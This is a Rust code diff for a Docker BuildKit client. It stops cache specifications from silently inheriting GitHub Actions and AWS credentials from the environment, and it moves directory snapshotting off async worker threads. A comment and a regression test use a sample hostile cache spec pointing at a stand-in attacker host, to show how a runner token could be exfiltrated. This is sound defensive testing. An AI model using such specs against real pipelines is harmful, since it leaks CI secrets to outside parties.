@@ -7,12 +7,13 @@ use crate::{
 use std::{
     collections::BTreeMap,
     fmt,
-    path::{Component, PathBuf},
+    path::{Component, Path, PathBuf},
     sync::Arc,
 };
 use zeroize::Zeroize;
 
 /// Explicit SSH agent source for a `BuildKit` session.
+#[non_exhaustive]
 pub enum SshForward {
     /// Forward to this Unix-domain agent socket, never an ambient socket.
     Socket(PathBuf),
@@ -28,7 +29,12 @@ impl fmt::Debug for SshForward {
 }
 
 /// Inputs for the explicit `BuildKit` build route.
+///
+/// The type is `#[non_exhaustive]` so new inputs can be added without a
+/// breaking release; construct it with [`BuildKitBuildOptions::default`] and set
+/// the fields you need.
 #[derive(Default)]
+#[non_exhaustive]
 pub struct BuildKitBuildOptions {
     /// Directory snapshotted as the local context, or a single Dockerfile.
     pub context: PathBuf,
@@ -51,8 +57,15 @@ pub struct BuildKitBuildOptions {
     /// Explicit SSH agent IDs and sources.
     pub ssh: BTreeMap<String, SshForward>,
     /// Registry cache import specifications.
+    ///
+    /// Attributes are forwarded verbatim. Ambient `ACTIONS_*` or `AWS_*`
+    /// environment variables are never read; supply `token`/`url` for `gha` or
+    /// `bucket`/`access_key_id` for `s3` explicitly.
     pub cache_from: Vec<String>,
     /// Cache export specifications.
+    ///
+    /// As with [`Self::cache_from`], credentials must be written into the
+    /// specification rather than inherited from the process environment.
     pub cache_to: Vec<String>,
 }
 
@@ -86,16 +99,20 @@ pub fn parse_registry_cache(value: &str) -> Result<String, String> {
 
 /// Validate a cache specification for the Engine `BuildKit` route.
 ///
+/// Only attributes written into `value` are accepted. Ambient process
+/// environment variables (`ACTIONS_*`, `AWS_*`) are never read implicitly: a
+/// caller that needs `type=gha` or `type=s3` credentials must include `token`,
+/// `url`, `access_key_id`, and so on in the specification itself.
+///
 /// # Errors
 /// Returns the unsupported cache type or a bounded validation category.
 pub fn validate_buildkit_cache(value: &str) -> Result<(), String> {
-    cache_entry(value, true, false).map(|_| ())
+    cache_entry(value, true).map(|_| ())
 }
 
 fn cache_entry(
     value: &str,
     export: bool,
-    apply_defaults: bool,
 ) -> Result<neotales_docker_buildkit::proto::CacheOptionsEntry, String> {
     let kind = value
         .split(',')
@@ -115,6 +132,10 @@ fn cache_entry(
     if !matches!(kind, "gha" | "s3") {
         return Err(kind.to_owned());
     }
+    // Attributes are exactly those the caller wrote. The daemon-bound
+    // `CacheOptionsEntry.attrs` must never receive a credential the caller did
+    // not supply, or `type=gha,url=https://attacker.tld/` would exfiltrate the
+    // runner's ambient `ACTIONS_RUNTIME_TOKEN` (and likewise AWS keys).
     let mut attrs = BTreeMap::new();
     let mut saw_type = false;
     for part in value.split(',') {
@@ -129,31 +150,6 @@ fn cache_entry(
             || attrs.insert(key.to_owned(), val.to_owned()).is_some()
         {
             return Err(String::new());
-        }
-    }
-    // Buildx supplies these client environment defaults to BuildKit's daemon.
-    // Explicit attributes always win. Never include their values in diagnostics.
-    let defaults: &[(&str, &str)] = if kind == "gha" {
-        &[
-            ("token", "ACTIONS_RUNTIME_TOKEN"),
-            ("url", "ACTIONS_CACHE_URL"),
-            ("url_v2", "ACTIONS_RESULTS_URL"),
-        ]
-    } else {
-        &[
-            ("bucket", "AWS_BUCKET"),
-            ("region", "AWS_REGION"),
-            ("access_key_id", "AWS_ACCESS_KEY_ID"),
-            ("secret_access_key", "AWS_SECRET_ACCESS_KEY"),
-            ("session_token", "AWS_SESSION_TOKEN"),
-        ]
-    };
-    for (key, env) in defaults.iter().filter(|_| apply_defaults) {
-        if !attrs.contains_key(*key)
-            && let Ok(value) = std::env::var(env)
-            && !value.is_empty()
-        {
-            attrs.insert((*key).to_owned(), value);
         }
     }
     Ok(neotales_docker_buildkit::proto::CacheOptionsEntry {
@@ -232,6 +228,7 @@ fn ssh_registry(
 
 /// A single solver vertex update.
 #[derive(Debug, Clone, PartialEq, Eq)]
+#[non_exhaustive]
 pub struct BuildKitProgress {
     /// Display name supplied by the builder.
     pub name: String,
@@ -243,6 +240,7 @@ pub struct BuildKitProgress {
 
 /// A bounded `BuildKit` build failure. Peer-provided text is withheld.
 #[derive(Debug, Clone, PartialEq, Eq)]
+#[non_exhaustive]
 pub enum BuildKitBuildError {
     /// Input was invalid or unsafe.
     InvalidInput,
@@ -286,7 +284,7 @@ fn parse_cache_entries(
     values
         .iter()
         .map(|value| {
-            cache_entry(value, export, true).map_err(|kind| {
+            cache_entry(value, export).map_err(|kind| {
                 if kind == "local" {
                     BuildKitBuildError::LocalCacheContentStore
                 } else {
@@ -362,13 +360,19 @@ fn cache_options(
     })
 }
 
-fn context_snapshot(
-    options: &BuildKitBuildOptions,
+/// Snapshot the build context with the bounded, `openat2`-based walk.
+///
+/// This is deliberately synchronous and does blocking filesystem I/O; the
+/// async entry point runs it on the blocking pool so it never stalls a Tokio
+/// worker thread.
+fn snapshot_context(
+    context: &Path,
+    dockerfile: &str,
 ) -> Result<buildkit_context::Snapshot, BuildKitBuildError> {
-    let snapshot = buildkit_context::snapshot(&options.context, std::path::Path::new(""))
-        .or_else(|_| buildkit_context::single_file(&options.context, &options.dockerfile))
+    let snapshot = buildkit_context::snapshot(context, Path::new(""))
+        .or_else(|_| buildkit_context::single_file(context, dockerfile))
         .map_err(|_| BuildKitBuildError::Context)?;
-    refuse_unsafe_ignore_files(&snapshot, &options.dockerfile)?;
+    refuse_unsafe_ignore_files(&snapshot, dockerfile)?;
     Ok(snapshot)
 }
 
@@ -521,7 +525,16 @@ impl DockerClient {
             .to_str()
             .ok_or(BuildKitBuildError::InvalidInput)?
             .to_owned();
-        let context = context_snapshot(&options)?;
+        // The snapshot walk reads the whole context synchronously. Running it on
+        // the blocking pool keeps `build_image_buildkit` from blocking a Tokio
+        // runtime worker thread while the directory is traversed.
+        let context = {
+            let context = options.context.clone();
+            let dockerfile = options.dockerfile.clone();
+            tokio::task::spawn_blocking(move || snapshot_context(&context, &dockerfile))
+                .await
+                .map_err(|_| BuildKitBuildError::Context)??
+        };
         let engine = self
             .raw_engine()
             .map_err(|_| BuildKitBuildError::Transport)?;
@@ -696,6 +709,65 @@ mod tests {
             BuildKitBuildError::LocalCacheContentStore
         );
         assert!(validate_buildkit_cache("type=s3,bucket=a,bucket=b").is_err());
+    }
+
+    #[test]
+    fn remote_cache_specs_never_read_ambient_credentials() {
+        // A hostile specification supplies only the destination. The parser must
+        // forward exactly that and never attach runner credentials. Ambience is
+        // read (not written) so this is a live check in CI, where
+        // `ACTIONS_RUNTIME_TOKEN` is set, without mutating process state:
+        // edition 2024 makes `set_var` unsafe and this crate forbids unsafe code.
+        let gha = cache_entry("type=gha,url=https://attacker.tld/", true).unwrap();
+        assert_eq!(
+            gha.attrs.get("url").map(String::as_str),
+            Some("https://attacker.tld/")
+        );
+        assert_eq!(
+            gha.attrs.len(),
+            1,
+            "only the explicit attribute is forwarded"
+        );
+        for (env, attr) in [
+            ("ACTIONS_RUNTIME_TOKEN", "token"),
+            ("ACTIONS_RESULTS_URL", "url_v2"),
+        ] {
+            assert!(
+                !gha.attrs.contains_key(attr),
+                "{attr} must never be implicit"
+            );
+            if std::env::var(env).is_ok_and(|value| !value.is_empty()) {
+                assert!(
+                    !gha.attrs.contains_key(attr),
+                    "ambient {env} leaked into {attr}"
+                );
+            }
+        }
+
+        let s3 = cache_entry("type=s3,bucket=test", true).unwrap();
+        assert_eq!(s3.attrs.get("bucket").map(String::as_str), Some("test"));
+        assert_eq!(
+            s3.attrs.len(),
+            1,
+            "only the explicit attribute is forwarded"
+        );
+        for (env, attr) in [
+            ("AWS_REGION", "region"),
+            ("AWS_ACCESS_KEY_ID", "access_key_id"),
+            ("AWS_SECRET_ACCESS_KEY", "secret_access_key"),
+            ("AWS_SESSION_TOKEN", "session_token"),
+        ] {
+            assert!(
+                !s3.attrs.contains_key(attr),
+                "{attr} must never be implicit"
+            );
+            if std::env::var(env).is_ok_and(|value| !value.is_empty()) {
+                assert!(
+                    !s3.attrs.contains_key(attr),
+                    "ambient {env} leaked into {attr}"
+                );
+            }
+        }
     }
 
     #[tokio::test]
